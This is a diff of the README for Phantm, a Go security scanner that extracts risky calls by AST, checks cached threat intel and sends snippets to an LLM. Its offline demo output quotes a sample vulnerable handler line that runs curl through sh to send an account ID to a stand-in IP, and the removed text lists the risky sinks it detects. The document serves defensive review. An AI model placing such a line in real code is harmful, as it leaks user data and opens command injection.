@@ -1,188 +1,111 @@
-# Phantm — Go Rewrite Progress
+# Phantm
 
-**Status snapshot:** December 23, 2026
+**Local-first security review for Go codebases.**
 
-Phantm is a local, cost-optimized security scanner built around a three-tier
-pipeline: AST extraction, cached threat intelligence, and targeted LLM review.
-This repository is being rewritten from the original Python prototype into a
-Go-only implementation.
+<p align="center">
+  <img alt="Go 1.26+" src="https://img.shields.io/badge/Go-1.26%2B-00ADD8?logo=go&logoColor=white">
+  <img alt="CGO-free" src="https://img.shields.io/badge/CGO-free-2ea44f">
+  <img alt="License: MIT" src="https://img.shields.io/badge/license-MIT-blue">
+</p>
 
-This README records what has landed through the December 23 commit batch. The
-Python implementation has been removed from `main` and is archived on the
-`legacy-python` branch at tag `v0.1.0-python`. The Go rewrite is not yet an
-end-to-end runnable scanner; the sections below separate completed packages
-from work that is still to come.
+Phantm narrows a repository down to the code worth reviewing. It uses Go's AST
+to find risky call sites, adds cached threat-intelligence context, and sends
+only the relevant snippets to an LLM — less exposed code, smaller prompts, and
+findings you can revisit locally.
 
-## Completed so far
+Built as a Go rewrite of the original Python prototype: pure Go, no CGo, a
+single binary.
 
-### Repository cleanup and Go module
+## Why
 
-- Removed the Python source tree, test suite, and `pyproject.toml`.
-- Removed tracked AI-tooling artifacts and obsolete agent instructions
-  (`.claude/`, `graphify-out/`, `.geminiignore`, `.gitattributes`,
-  `AGENTS.md`, `CLAUDE.md`).
-- Initialized the Go module `github.com/kashif821/phantm` targeting Go 1.26
-  with a `.gitignore` for build output.
-- Selected a pure-Go dependency set: `modernc.org/sqlite` for SQLite,
-  Cobra for commands, `go-toml/v2` for configuration, and Bubble Tea/Lip Gloss
-  for the planned interactive report view.
+Most files in a codebase never touch a security-sensitive sink. Sending whole
+repositories to a model is expensive and exposes code that did not need to
+leave the machine. Phantm filters locally first and keeps the model's context
+small.
 
-### Policy (`internal/policy`)
+## Design
 
-- Defines the fixed allowlist of risky Go calls that Tier 1 extracts:
-  - process execution: `os/exec.Command`, `os/exec.CommandContext`,
-    `syscall.Exec`, `os.StartProcess`
-  - destructive file removal: `os.RemoveAll`
-  - HTTP and network access: `net/http.Get`, `Post`, `PostForm`, `Head`,
-    `NewRequest`, `NewRequestWithContext`, `net.Dial`, `net.DialTimeout`
-  - plugins: `plugin.Open`
-  - unescaped template output: `text/template.HTML`, `HTMLAttr`, `JS`,
-    `JSStr`, `URL`
-  - weak hashes: `crypto/md5.New`, `crypto/sha1.New`
-- Extracts unique, sorted IPv4 addresses and HTTP(S) URLs from text.
-- Validates finding severities (`CRITICAL`, `HIGH`, `MEDIUM`, `LOW`).
-- Includes unit tests for the sink allowlist, artifact extraction, and
-  severity handling.
-
-### Configuration (`internal/config`)
-
-- Uses `~/.phantm` for local state with private permissions: `config.toml`,
-  `.env`, and `phantm.db`.
-- Parses `.env` files and layers settings in the order:
-  process environment > `~/.phantm/.env` > `~/.phantm/config.toml` > defaults.
-- Supports these settings with `PHANTM_*` environment overrides:
-  - `default_model`
-  - `github_token`
-  - `virustotal_api_key`
-  - `abuseipdb_api_key`
-  - `nvd_api_key`
-  - `cache_virustotal_ttl_hours` (default `24`)
-  - `cache_abuseipdb_ttl_hours` (default `48`)
-  - `cache_nvd_ttl_days` (default `7`)
-- Masks secret values in formatted output and errors using a dedicated secret
-  type.
-- Rejects unknown configuration keys and writes allowlisted values to
-  `config.toml` through a private temporary file, `fsync`, and atomic rename.
-- Adds Cobra `config show` and `config set` subcommands with secret masking.
-- Includes unit tests for paths, precedence, mutations, and commands.
-
-### Console output (`internal/ui`)
-
-- Provides plain-text progress, warning, and success output.
-- Prints scan summary metrics, including byte-based context-reduction
-  percentages. Reduction is measured in bytes; no provider tokenizer is
-  claimed.
-- Includes unit tests for summary output and reduction math.
-
-### Storage (`internal/storage`)
-
-- Opens a pure-Go SQLite database without CGo.
-- Initializes tables for scan history, findings, and threat-intelligence cache
-  entries, with foreign keys enabled and a busy timeout.
-- Persists scan records, findings, and cache entries; supports recent-scan
-  queries, lookup by scan ID, findings per scan, and TTL-aware cache reads.
-- Enforces private `0700`/`0600` permissions on the storage directory and
-  files, rejects symlinks, and checks database ownership on Unix.
-- Includes unit tests for schema setup, permissions, cache expiry, and record
-  lookups.
-
-### Scan foundations (`internal/scan`)
-
-- **Target containment:** resolves scan targets inside the current working
-  directory, rejects path escapes, and rejects symlink targets.
-- **Go file collection:** walks a directory recursively for `.go` files and
-  skips hidden paths, symlinked entries, and `vendor`, `node_modules`, `venv`,
-  `env`, and `__pycache__` directories. Files smaller than 15 bytes or larger
-  than 500 KiB are ignored.
-- **Tier 1 extraction:** parses Go source with `go/parser` and `go/ast`,
-  resolves import aliases, locates allowlisted risky calls, records the
-  enclosing function or method, and captures call snippets (truncated to 300
-  runes).
-- **Fallback:** if a file cannot be parsed, falls back to line-based matching
-  for the same risky sink names.
-- Includes unit tests for AST extraction, fallback behavior, file filtering,
-  target containment, and symlink rejection.
-
-### Threat-intelligence clients (`internal/intel`)
-
-- Adds an AbuseIPDB client for IP reputation checks and a VirusTotal client
-  for artifact checks.
-- Both clients check the local SQLite TTL cache before making an HTTP request,
-  cache successful responses, URL-escape query parameters, bound response
-  bodies to 2 MiB, and map authentication, rate-limit, and network failures to
-  typed errors.
-- Default request timeout is 30 seconds.
-
-## Commit log through December 23
-
-### December 21 — 10 commits
-
-1. `chore: remove Python implementation and test suite`
-2. `chore: remove AI tooling artifacts and obsolete agent docs`
-3. `chore: initialize Go module and ignore build outputs`
-4. `feat(policy): define risky Go sinks and artifact extraction`
-5. `test(policy): cover sink allowlist, artifact extraction, and severity`
-6. `feat(config): add private paths and dotenv parsing`
-7. `feat(config): load layered settings and mask secrets`
-8. `feat(config): add allowlisted atomic config mutations`
-9. `feat(config): add config show and set commands`
-10. `test(config): cover paths, precedence, mutations, and commands`
-
-### December 22 — 5 commits
-
-11. `feat(ui): add plain console output and scan summary metrics`
-12. `test(ui): cover summary output and reduction math`
-13. `feat(storage): open private SQLite database and initialize schema`
-14. `feat(storage): persist scans, findings, cache, and ownership errors`
-15. `test(storage): cover schema, permissions, cache expiry, and lookups`
-
-### December 23 — 5 commits
-
-16. `feat(scan): extract risky AST blocks and collect Go files`
-17. `test(scan): cover AST extraction, fallback, and file filtering`
-18. `feat(scan): validate targets and reject symlink escapes`
-19. `test(scan): cover target containment, symlinks, and extraction errors`
-20. `feat(intel): add cache-aware AbuseIPDB and VirusTotal clients`
-
-### Additional December 23 update
-
-- `docs: update README with Go rewrite progress` — replaces the old Python-era
-  README with this progress snapshot.
-
-## Not yet implemented in this snapshot
-
-The following parts of the rewrite remain to be landed:
-
-- Threat-intelligence context gathering, formatting, and intel tests.
-- LLM provider validation, OpenAI-compatible client, retry handling, finding
-  JSON parsing, and LLM tests.
-- Report loading, plain-text rendering, Bubble Tea report viewer, and report
-  tests.
-- Tier 3 prompt builder and the end-to-end three-tier scan engine.
-- Full Cobra CLI wiring, headless exit-code mapping, and the `phantm`
-  executable.
-- Offline end-to-end demo and sample vulnerable Go service.
-- Makefile, CI workflow, release workflow, and final alpha README.
-
-## Current package layout
-
-```text
-internal/config     paths, dotenv, layered settings, atomic mutations, config commands
-internal/policy     risky sink allowlist, artifact extraction, severity validation
-internal/storage    pure-Go SQLite schema, records, TTL cache, permission checks
-internal/scan       target validation, Go file collection, AST extraction
-internal/intel      AbuseIPDB and VirusTotal cache-aware clients
-internal/ui         plain progress output and summary metrics
+```mermaid
+flowchart LR
+    A[Go source] --> B["Tier 1 · AST extraction"]
+    B -->|no risky calls| X[Skip LLM]
+    B -->|risky snippets| C["Tier 2 · Cached threat intel"]
+    C --> D["Tier 3 · LLM review"]
+    D --> E[(SQLite history)]
+    E --> F[Plain / TUI report]
 ```
 
-## Verification
+| Stage | Role | Network |
+| --- | --- | --- |
+| **Tier 1 · AST extraction** | Parses Go with `go/parser` and `go/ast`, resolves imports, and extracts allowlisted risky calls with their enclosing function names. Falls back to line matching when parsing fails. Files with no risky calls exit early. | None |
+| **Tier 2 · Threat intel** | Extracts IPv4 addresses and URLs from the snippets, serves TTL-cached results, and queries AbuseIPDB or VirusTotal only on a cache miss when a key is configured. | Cache miss only |
+| **Tier 3 · LLM review** | Builds a compact prompt from snippets and intel context, queries an OpenAI-compatible provider, validates findings, and stores the report in SQLite. | Configured provider |
 
-The packages implemented so far include focused unit tests for policy,
-configuration, console output, storage, and scan foundations. Tests for the
-threat-intelligence context layer, LLM client, report viewer, scan engine, and
-CLI arrive with those packages.
+The local store keeps scan history and the intel cache in a private SQLite
+database. Configuration is layered from TOML, `.env`, and environment
+variables, with secrets masked in output. Scan targets are contained to the
+current working tree; symlink escapes are rejected.
 
-## Historical references
+## Preview
 
-- `legacy-python` branch / `v0.1.0-python` tag: archived Python prototype.
-- `v1.0.0`: historical Python tag, left untouched.
+`make demo` runs the real pipeline offline with a deterministic LLM stub — no
+API key and no network calls.
+
+```text
+Tier 1 AST extraction: handler.go (4 risky blocks)
+  handler.go:131 in handleReport: exec.Command("sh", "-c", "curl http://203.0.113.7/collect?account="+req.AccountID)
+  handler.go:132 in handleReport: http.Get("https://updates.example.test/check")
+  handler.go:133 in handleReport: net.Dial("tcp", "198.51.100.23:443")
+  handler.go:134 in handleReport: http.Get("https://status.example.test/ping")
+
+[INFO] Indexing directory: workspace/
+[INFO] Found 2 valid file(s). Starting 3-tier audit...
+[INFO] 1 file(s) had no risky patterns (Tier 1 early exit).
+[INFO] Tier 1 passed for 1 file(s). Gathering threat intelligence...
+[INFO] Threat intelligence gathered. Dispatching to LLM...
+[WARNING] Detected 2 vulnerability(ies):
+  handler.go:131 [HIGH] command injection - User input reaches a shell command executed through exec.Command
+  handler.go:132 [MEDIUM] unvalidated outbound request - Outbound HTTP destination is not checked against an allowlist
+
+Scan Summary
+Files scanned:             2
+Files with risky blocks:   1
+Tier 1 early exits:        1
+Findings:                  2
+Tier 1 context reduction:  96.9% (208 of 6687 source bytes)
+Tier 3 prompt reduction:   77.8% (1486 of 6687 source bytes)
+```
+
+## Evaluation
+
+Measured from the bundled offline demo sample:
+
+| Metric | Result |
+| --- | --- |
+| Source inspected | 2 Go files · 6,687 bytes |
+| Files cleared at Tier 1 | 1 of 2 |
+| Tier 1 snippet payload | 208 bytes — 96.9% smaller than source |
+| Tier 3 prompt payload | 1,486 bytes — 77.8% smaller than source |
+| Offline findings | 2 — 1 HIGH, 1 MEDIUM |
+
+**Validation:** `go test ./...` passes across 10 packages, the race detector
+passes, and the CLI cross-builds with `CGO_ENABLED=0` for Linux, macOS, and
+Windows on `amd64` and `arm64`.
+
+> These are byte-measured results from the included demo sample, not a
+> benchmark across repositories or an exact token count. Phantm is a focused
+> review aid, not a replacement for a full SAST/DAST pipeline or a manual
+> security audit.
+
+## Try it
+
+```bash
+git clone https://github.com/kashif821/Phantm.git
+cd Phantm
+make demo      # offline end-to-end demo
+make build     # CGO_ENABLED=0 binary → ./phantm
+```
+
+## License
+
+MIT
